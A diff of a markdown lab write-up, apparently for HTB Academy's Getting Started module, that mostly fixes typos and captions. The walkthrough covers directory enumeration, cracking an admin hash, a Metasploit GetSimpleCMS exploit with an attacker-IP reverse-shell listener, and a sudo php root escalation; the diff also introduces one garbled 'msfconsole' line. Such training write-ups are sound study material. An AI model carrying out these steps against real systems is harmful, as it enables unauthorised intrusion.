 
@@ -787,10 +793,10 @@ gobuster dir -u http://<target-IP> -w
 *
 
 ![Figure 29.1 — Lab execution and output verification (Page 29)](/assets/images/posts/htb-academy/getting-started/p029_01.jpg)
-*_Figure 29.1 — Lab execution and output verification (Page 29)_*
+*Figure 29.1 — Lab execution and output verification (Page 29)*
 
 ![Figure 29.2 — Lab execution and output verification (Page 29)](/assets/images/posts/htb-academy/getting-started/p029_02.png)
-*_Figure 29.2 — Lab execution and output verification (Page 29)_*
+*Figure 29.2 — Lab execution and output verification (Page 29)*
 
 
 There are several interesting looking websites, the first one is the '/admin':
@@ -798,75 +804,74 @@ There are several interesting looking websites, the first one is the '/admin':
 
 
 We are in need of credentials.
-Lets go to the '/data' path:
+Let's go to the '/data' path:
 `http://<target-IP>/data`
 
 ![Figure 30.1 — Lab execution and output verification (Page 30)](/assets/images/posts/htb-academy/getting-started/p030_01.jpg)
-*_Figure 30.1 — Lab execution and output verification (Page 30)_*
+*Figure 30.1 — Lab execution and output verification (Page 30)*
 
 ![Figure 30.2 — Lab execution and output verification (Page 30)](/assets/images/posts/htb-academy/getting-started/p030_02.jpg)
-*_Figure 30.2 — Lab execution and output verification (Page 30)_*
+*Figure 30.2 — Lab execution and output verification (Page 30)*
 
 ![Figure 30.3 — Lab execution and output verification (Page 30)](/assets/images/posts/htb-academy/getting-started/p030_03.jpg)
-*_Figure 30.3 — Lab execution and output verification (Page 30)_*
+*Figure 30.3 — Lab execution and output verification (Page 30)*
 
 
 And to 'users' directory:
 
-Lets open the 'admin.xml' file:
+Let's open the 'admin.xml' file:
 
-We have here a username 'admin' and hashed password. Lets attempt to
+We have here a username 'admin' and hashed password. Let's attempt to
 decrypt the hash, for that we will first have to determine the hash type. It can
 be done in the 'hash-analyzer' website:
 
 ![Figure 31.1 — Lab execution and output verification (Page 31)](/assets/images/posts/htb-academy/getting-started/p031_01.jpg)
-*_Figure 31.1 — Lab execution and output verification (Page 31)_*
+*Figure 31.1 — Lab execution and output verification (Page 31)*
 
 ![Figure 31.2 — Lab execution and output verification (Page 31)](/assets/images/posts/htb-academy/getting-started/p031_02.png)
-*_Figure 31.2 — Lab execution and output verification (Page 31)_*
+*Figure 31.2 — Lab execution and output verification (Page 31)*
 
 ![Figure 31.3 — Lab execution and output verification (Page 31)](/assets/images/posts/htb-academy/getting-started/p031_03.png)
-*_Figure 31.3 — Lab execution and output verification (Page 31)_*
+*Figure 31.3 — Lab execution and output verification (Page 31)*
 
 
 the hash is most likely 'SHA1' . We can decrypt it in this website:
 
 The password is admin.
-Lets enter the admin page using the credentials 'admin:admin':
+Let's enter the admin page using the credentials 'admin:admin':
 
-we are in, lets to go 'Support':
+we are in, let's to go 'Support':
 
 ![Figure 32.1 — Lab execution and output verification (Page 32)](/assets/images/posts/htb-academy/getting-started/p032_01.png)
-*_Figure 32.1 — Lab execution and output verification (Page 32)_*
+*Figure 32.1 — Lab execution and output verification (Page 32)*
 
 ![Figure 32.2 — Lab execution and output verification (Page 32)](/assets/images/posts/htb-academy/getting-started/p032_02.jpg)
-*_Figure 32.2 — Lab execution and output verification (Page 32)_*
+*Figure 32.2 — Lab execution and output verification (Page 32)*
 
 ![Figure 32.3 — Lab execution and output verification (Page 32)](/assets/images/posts/htb-academy/getting-started/p032_03.jpg)
-*_Figure 32.3 — Lab execution and output verification (Page 32)_*
+*Figure 32.3 — Lab execution and output verification (Page 32)*
 
 
-We can observe that the CMS 'GetSimple' version is 3.3.15. lets google search
+We can observe that the CMS 'GetSimple' version is 3.3.15. let's google search
 the exploit:
 
 The first result is this exploit
 
 This is a Metasploit module.
-Lets open up Metasploit:
+Let's open up Metasploit:
 ```bash
-msfconsole
+msfconsole and search for 'GetSimpleCMS'
 ```
-and search for 'GetSimpleCMS'
 search GetSimpleCMS
 
 ![Figure 33.1 — Lab execution and output verification (Page 33)](/assets/images/posts/htb-academy/getting-started/p033_01.jpg)
-*_Figure 33.1 — Lab execution and output verification (Page 33)_*
+*Figure 33.1 — Lab execution and output verification (Page 33)*
 
 ![Figure 33.2 — Lab execution and output verification (Page 33)](/assets/images/posts/htb-academy/getting-started/p033_02.png)
-*_Figure 33.2 — Lab execution and output verification (Page 33)_*
+*Figure 33.2 — Lab execution and output verification (Page 33)*
 
 ![Figure 33.3 — Lab execution and output verification (Page 33)](/assets/images/posts/htb-academy/getting-started/p033_03.jpg)
-*_Figure 33.3 — Lab execution and output verification (Page 33)_*
+*Figure 33.3 — Lab execution and output verification (Page 33)*
 
 
 We choose the latter:
@@ -875,7 +880,7 @@ use 1
 ```
 
 
-Lets run 'options' to see what we need:
+Let's run 'options' to see what we need:
 options
 
 
@@ -888,16 +893,16 @@ set LHOST <attacker-IP>
 ```
 
 ![Figure 34.1 — Lab execution and output verification (Page 34)](/assets/images/posts/htb-academy/getting-started/p034_01.jpg)
-*_Figure 34.1 — Lab execution and output verification (Page 34)_*
+*Figure 34.1 — Lab execution and output verification (Page 34)*
 
 ![Figure 34.2 — Lab execution and output verification (Page 34)](/assets/images/posts/htb-academy/getting-started/p034_02.jpg)
-*_Figure 34.2 — Lab execution and output verification (Page 34)_*
+*Figure 34.2 — Lab execution and output verification (Page 34)*
 
 ![Figure 34.3 — Lab execution and output verification (Page 34)](/assets/images/posts/htb-academy/getting-started/p034_03.jpg)
-*_Figure 34.3 — Lab execution and output verification (Page 34)_*
+*Figure 34.3 — Lab execution and output verification (Page 34)*
 
 ![Figure 34.4 — Lab execution and output verification (Page 34)](/assets/images/posts/htb-academy/getting-started/p034_04.jpg)
-*_Figure 34.4 — Lab execution and output verification (Page 34)_*
+*Figure 34.4 — Lab execution and output verification (Page 34)*
 
 
 And when everything is ready, we hit 'exploit' to run the exploit on the target:
@@ -907,35 +912,35 @@ exploit
 
 
 The exploit worked. A shell is opened to the target machine.
-lets see what user is on the machine by looking at the '/home' directory:
+let's see what user is on the machine by looking at the '/home' directory:
 ```bash
 ls /home
 ```
 
 
-It seems there is a user called 'mrb3n' . lets confirm the flag is in his homs
+It seems there is a user called 'mrb3n' . let's confirm the flag is in his homs
 directory:
 ```bash
 ls /home/mrb3n/user.txt
 ```
 
 
-Flag existence confirmed, and its available for read. Lets get it:
+Flag existence confirmed, and its available for read. Let's get it:
 ```bash
 cat /home/mrb3n/user.txt
 ```
 
 ![Figure 35.1 — Lab execution and output verification (Page 35)](/assets/images/posts/htb-academy/getting-started/p035_01.jpg)
-*_Figure 35.1 — Lab execution and output verification (Page 35)_*
+*Figure 35.1 — Lab execution and output verification (Page 35)*
 
 ![Figure 35.2 — Lab execution and output verification (Page 35)](/assets/images/posts/htb-academy/getting-started/p035_02.jpg)
-*_Figure 35.2 — Lab execution and output verification (Page 35)_*
+*Figure 35.2 — Lab execution and output verification (Page 35)*
 
 ![Figure 35.3 — Lab execution and output verification (Page 35)](/assets/images/posts/htb-academy/getting-started/p035_03.jpg)
-*_Figure 35.3 — Lab execution and output verification (Page 35)_*
+*Figure 35.3 — Lab execution and output verification (Page 35)*
 
 ![Figure 35.4 — Lab execution and output verification (Page 35)](/assets/images/posts/htb-academy/getting-started/p035_04.jpg)
-*_Figure 35.4 — Lab execution and output verification (Page 35)_*
+*Figure 35.4 — Lab execution and output verification (Page 35)*
 
 
 > **Lab Question (Page 36)**: After obtaining a foothold on the target, escalate privileges to root and submit the contents of the root.txt flag.
@@ -954,7 +959,7 @@ python3 -c 'import pty; pty.spawn("/bin/bash")'
 ```
 
 
-Now that we have it, lets run
+Now that we have it, let's run
 ```bash
 sudo -l
 ```
@@ -968,20 +973,20 @@ sudo -u root /usr/bin/php -r 'system("/bin/bash");'
 ```
 to login to root
 
-We have a root shell (denoted by '#'), lets confirm the 'root.txt' existence in the
+We have a root shell (denoted by '#'), let's confirm the 'root.txt' existence in the
 root directory:
 ```bash
 ls /root/root.txt
 ```
 
 ![Figure 36.1 — Lab execution and output verification (Page 36)](/assets/images/posts/htb-academy/getting-started/p036_01.jpg)
-*_Figure 36.1 — Lab execution and output verification (Page 36)_*
+*Figure 36.1 — Lab execution and output verification (Page 36)*
 
 ![Figure 36.2 — Lab execution and output verification (Page 36)](/assets/images/posts/htb-academy/getting-started/p036_02.jpg)
-*_Figure 36.2 — Lab execution and output verification (Page 36)_*
+*Figure 36.2 — Lab execution and output verification (Page 36)*
 
 ![Figure 36.3 — Lab execution and output verification (Page 36)](/assets/images/posts/htb-academy/getting-started/p036_03.jpg)
-*_Figure 36.3 — Lab execution and output verification (Page 36)_*
+*Figure 36.3 — Lab execution and output verification (Page 36)*
 
 
 It does! Now let's obtain the flag:
@@ -990,10 +995,10 @@ cat /root/root.txt
 ```
 
 ![Figure 37.1 — Lab execution and output verification (Page 37)](/assets/images/posts/htb-academy/getting-started/p037_01.jpg)
-*_Figure 37.1 — Lab execution and output verification (Page 37)_*
+*Figure 37.1 — Lab execution and output verification (Page 37)*
 
 ![Figure 37.2 — Lab execution and output verification (Page 37)](/assets/images/posts/htb-academy/getting-started/p037_02.jpg)
-*_Figure 37.2 — Lab execution and output verification (Page 37)_*
+*Figure 37.2 — Lab execution and output verification (Page 37)*
 
 
 ---
